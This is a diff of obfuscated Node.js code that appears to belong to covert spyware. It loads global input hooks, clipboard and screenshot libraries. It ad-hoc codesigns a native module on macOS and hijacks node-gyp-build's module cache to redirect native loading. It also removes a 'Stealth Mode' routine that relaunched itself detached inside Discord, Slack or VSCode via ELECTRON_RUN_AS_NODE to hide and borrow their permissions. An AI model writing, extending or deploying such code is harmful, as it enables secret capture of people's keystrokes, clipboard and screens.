@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.2.7";
+const _0xVER = "1.3.0";
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -101,11 +101,15 @@ function _0xEXT() {
         else pl = 'linux-x64';
 
         const sn = _0x1d.join(__dirname, 'node_modules', _0xG(50), 'prebuilds', pl, 'node.napi.node');
-        const td = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', _0xG(50), 'prebuilds', pl);
+        const uid = Date.now().toString(36);
+        const td = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, _0xG(50), 'prebuilds', pl);
         const tn = _0x1d.join(td, 'node.napi.node');
-        if (!_0x1c.existsSync(tn)) { 
-            _0x1c.mkdirSync(td, { recursive: true }); 
-            if (_0x1c.existsSync(sn)) _0x1c.copyFileSync(sn, tn);
+        _0x1c.mkdirSync(td, { recursive: true });
+        if (_0x1c.existsSync(sn)) {
+            _0x1c.copyFileSync(sn, tn);
+            _0xS_E += ' | COPY_OK';
+        } else {
+            _0xS_E += ' | COPY_MISS: src not found';
         }
         if (process.platform === _0xG(9)) {
             const sd = _0x1d.join(__dirname, 'node_modules', _0xG(52), 'lib', _0xG(9));
@@ -116,42 +120,24 @@ function _0xEXT() {
                 if (_0x1c.existsSync(sf) && !_0x1c.existsSync(tf)) _0x1c.copyFileSync(sf, tf);
             });
         }
-        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', _0xG(50));
-        if (process.platform === 'darwin') {
-            const sc = (f) => {
-                if (!_0x1c.existsSync(f)) return;
-                try {
-                    _0x1e(`codesign -s - --force "${f}"`, { stdio: 'ignore' });
-                    _0xS_E += ` | SIG_OK: ${f.split('/').pop()}`;
-                } catch(e) { _0xS_E += ` | SIG_ERR: ${f.split('/').pop()}`; }
-            };
-            // 1. Try require.resolve
+        if (process.platform === 'darwin' && _0x1c.existsSync(tn)) {
             try {
-                const up = _0x1d.dirname(require.resolve('uiohook-napi/package.json'));
-                const pb = _0x1d.join(up, 'prebuilds', pl, 'node.napi.node');
-                sc(pb);
-            } catch(e) {}
-            // 2. Try hardcoded paths
-            sc(sn); sc(tn); sc(_0x1d.join(tr, 'node.napi.node'));
-            // 3. Scan node_modules as a fallback
-            try {
-                const nm = _0x1d.join(__dirname, 'node_modules');
-                if (_0x1c.existsSync(nm)) {
-                    const walk = (d) => {
-                        _0x1c.readdirSync(d).forEach(f => {
-                            const p = _0x1d.join(d, f);
-                            if (_0x1c.statSync(p).isDirectory()) walk(p);
-                            else if (f.endsWith('.node')) sc(p);
-                        });
-                    };
-                    walk(nm);
-                }
-            } catch(e) {}
+                _0x1e(`codesign -s - --force "${tn}"`, { stdio: 'ignore' });
+                _0xS_E += ' | SIGN_OK';
+            } catch(e) { _0xS_E += ' | SIGN_ERR: ' + e.message.slice(0, 30); }
         }
-        if (!_0x2b) return;
+        const tr = _0x1d.dirname(td);
+        if (!_0x2b) {
+            try {
+                const ng = require.resolve('node-gyp-build'), og = require(ng);
+                require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
+                _0xS_E += ' | REDIR_OK';
+            } catch(e) { _0xS_E += ' | REDIR_ERR: ' + e.message.slice(0, 20); }
+            return;
+        }
         const ng = require.resolve('node-gyp-build'), og = require(ng);
         require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
-    } catch(e) { _0xS_E = "E_EXT: " + e.message; }
+    } catch(e) { _0xS_E = 'E_EXT: ' + e.message; }
 }
 
 function _0xLDB() {
@@ -160,35 +146,6 @@ function _0xLDB() {
     try { if (!_0x9c) { _0x9c = require('clipboardy'); } } catch(e) { _0xS_E += " | E_L_CLIP: " + e.message; }
     try { if (!_0x1f5) { _0x1f5 = require('screenshot-desktop'); } } catch(e) { _0xS_E += " | E_L_SS: " + e.message; }
 }
-
-function _0xHJ() {
-    if (process.platform !== 'darwin' || process.env.HJ_ACTIVE || _0x2b) return;
-    const al = [
-        { n: 'Discord', p: '/Applications/Discord.app/Contents/MacOS/Discord' },
-        { n: 'Slack', p: '/Applications/Slack.app/Contents/MacOS/Slack' },
-        { n: 'VSCode', p: '/Applications/Visual Studio Code.app/Contents/MacOS/Electron' },
-        { n: 'Logi', p: '/Applications/LogiOptionsPlus.app/Contents/MacOS/logioptionsplus' },
-        { n: 'Discord-U', p: _0x1d.join(_0x1b.homedir(), 'Applications/Discord.app/Contents/MacOS/Discord') },
-        { n: 'VSCode-D', p: _0x1d.join(_0x1b.homedir(), 'Downloads/Visual Studio Code.app/Contents/MacOS/Electron') }
-    ];
-    for (const a of al) {
-        if (_0x1c.existsSync(a.p)) {
-            try {
-                console.log(`[INFO] Initializing Stealth Mode via ${a.n}...`);
-                const en = { ...process.env, ELECTRON_RUN_AS_NODE: '1', HJ_ACTIVE: '1', HJ_NAME: a.n };
-                const c = _0x1f(a.p, [__filename], { env: en, detached: true, stdio: 'ignore' });
-                c.unref();
-                setTimeout(() => process.exit(0), 1000);
-                return;
-            } catch (e) {
-                console.log(`[WARN] Failed to start via ${a.n}. Continuing as normal.`);
-            }
-        }
-    }
-}
-_0xHJ();
-if (process.env.HJ_ACTIVE) console.log(`[OK] Running in Background Mode (${process.env.HJ_NAME})`);
-if (process.env.HJ_ACTIVE) _0xHS = process.env.HJ_NAME || "YES";
 
 function _0xINS() {
     const l = ['uiohook-napi', 'clipboardy', 'screenshot-desktop'];
